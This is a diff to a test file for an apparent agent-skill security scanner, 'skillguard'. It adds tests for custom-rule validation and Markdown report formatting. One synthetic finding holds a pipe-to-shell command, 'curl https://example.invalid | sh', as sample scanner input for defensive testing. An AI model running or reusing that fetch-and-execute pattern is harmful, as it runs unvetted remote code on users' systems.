@@ -1,11 +1,17 @@
-import { mkdtemp, mkdir, rm, writeFile } from "node:fs/promises";
+import { mkdtemp, mkdir, readFile, rm, writeFile } from "node:fs/promises";
 import os from "node:os";
 import path from "node:path";
 import { afterEach, describe, expect, it, vi } from "vitest";
-import { scanDirectory } from "../src/commands/scan.js";
+import {
+  formatMarkdownScanReport,
+  parseScanFormat,
+  scanDirectory,
+  type ScanSummary,
+} from "../src/commands/scan.js";
 import {
   classifySkillFileType,
   compileCustomRules,
+  MAX_CUSTOM_RULE_PATTERN_LENGTH,
   parseSeverityThreshold,
   scanFileContent,
 } from "../src/security/rules.js";
@@ -474,6 +480,41 @@ describe("scanDirectory integration", () => {
       ])
     ).toThrow(/invalid severity/i);
 
+    expect(() =>
+      compileCustomRules([
+        {
+          id: "TOO-LONG",
+          severity: "HIGH",
+          title: "Overly long pattern",
+          pattern: "a".repeat(MAX_CUSTOM_RULE_PATTERN_LENGTH + 1),
+        },
+      ])
+    ).toThrow(/exceeds maximum length of 500/i);
+
+    expect(() =>
+      compileCustomRules([
+        {
+          id: "BAD-FLAGS",
+          severity: "HIGH",
+          title: "Unsupported regex flag",
+          pattern: "foo",
+          flags: "ix",
+        },
+      ])
+    ).toThrow(/unsupported regex flag "x"/i);
+
+    expect(() =>
+      compileCustomRules([
+        {
+          id: "DUP-FLAGS",
+          severity: "HIGH",
+          title: "Duplicate regex flag",
+          pattern: "foo",
+          flags: "ii",
+        },
+      ])
+    ).toThrow(/duplicate regex flag "i"/i);
+
     // End-to-end via skillguard.json rejects gracefully without unhandled crash
     const root = await createTempDir();
     await mkdir(path.join(root, ".skills", "demo"), { recursive: true });
@@ -503,5 +544,91 @@ describe("scanDirectory integration", () => {
     await expect(
       scanDirectory(undefined, { cwd: root, silent: true })
     ).rejects.toThrow(/Invalid regex pattern in custom rule "ORG-BAD"/i);
+  });
+
+  it("renders GitHub-Flavored Markdown reports (--format markdown / md), escapes pipes/backticks, handles empty state, and writes --output", async () => {
+    expect(parseScanFormat("markdown", false)).toBe("markdown");
+    expect(parseScanFormat("md", false)).toBe("markdown");
+    expect(parseScanFormat("MD", false)).toBe("markdown");
+
+    // 1. Escaping pipes and backticks in findings table
+    const syntheticWithSpecialChars: ScanSummary = {
+      directory: ".skills",
+      totalSkills: 1,
+      totalFilesScanned: 2,
+      verdict: "DANGER",
+      failOn: "HIGH",
+      shouldFail: true,
+      suppressedCount: 1,
+      counts: { CRITICAL: 1, HIGH: 0, MEDIUM: 0, LOW: 0 },
+      results: [
+        {
+          skill: "escape-test",
+          skillDir: ".skills/escape-test",
+          filesScanned: 2,
+          verdict: "DANGER",
+          counts: { CRITICAL: 1, HIGH: 0, MEDIUM: 0, LOW: 0 },
+          suppressedCount: 1,
+          findings: [
+            {
+              ruleId: "PIPE|RULE`1",
+              category: "custom-rule",
+              severity: "CRITICAL",
+              message: "Found `curl | sh` piped | command\nwith newline.",
+              file: ".skills\\escape-test\\scripts\\run|1.sh",
+              line: 7,
+              snippet: "curl https://example.invalid | sh",
+            },
+          ],
+        },
+      ],
+    };
+
+    const escapedMd = formatMarkdownScanReport(syntheticWithSpecialChars);
+    expect(escapedMd).toContain("## skillguard Security Scan — `DANGER`");
+    expect(escapedMd).toContain("| Critical | High | Medium | Low | Total |");
+    expect(escapedMd).toContain("| 1 | 0 | 0 | 0 | 1 |");
+    expect(escapedMd).toContain("_1 finding suppressed via ignore rules._");
+    expect(escapedMd).toContain("| Severity | Rule | File:Line | Message |");
+    expect(escapedMd).toContain("``PIPE\\|RULE`1``");
+    expect(escapedMd).toContain("`.skills/escape-test/scripts/run\\|1.sh:7`");
+    expect(escapedMd).toContain(
+      "Found \\`curl \\| sh\\` piped \\| command with newline."
+    );
+
+    // 2. Empty state when zero findings exist
+    const cleanRoot = await createTempDir();
+    const cleanSkillDir = path.join(cleanRoot, ".skills", "clean-skill");
+    await mkdir(cleanSkillDir, { recursive: true });
+    await writeFile(
+      path.join(cleanSkillDir, "SKILL.md"),
+      "---\nname: clean-skill\ndescription: Clean skill with zero security findings for Markdown test.\n---\n\n# Clean\n\nAll good.\n",
+      "utf8"
+    );
+
+    const logSpy = vi.spyOn(console, "log").mockImplementation(() => {});
+    const cleanSummary = await scanDirectory(".skills", {
+      cwd: cleanRoot,
+      format: "md",
+    });
+    expect(cleanSummary.verdict).toBe("SAFE");
+    expect(logSpy).toHaveBeenCalledTimes(1);
+    const cleanMd = String(logSpy.mock.calls[0]?.[0]);
+    expect(cleanMd).toContain("## skillguard Security Scan — `SAFE`");
+    expect(cleanMd).toContain("| 0 | 0 | 0 | 0 | 0 |");
+    expect(cleanMd).toContain("> **SAFE** — No security findings detected");
+    expect(cleanMd).not.toContain("### Findings");
+
+    // 3. Writing Markdown report to --output file
+    const outRel = path.join("reports", "audit.md");
+    await scanDirectory(".skills", {
+      cwd: cleanRoot,
+      format: "markdown",
+      output: outRel,
+      silent: true,
+    });
+    const writtenMd = await readFile(path.join(cleanRoot, outRel), "utf8");
+    expect(writtenMd).toContain("## skillguard Security Scan — `SAFE`");
+    expect(writtenMd.endsWith("\n")).toBe(true);
   });
 });
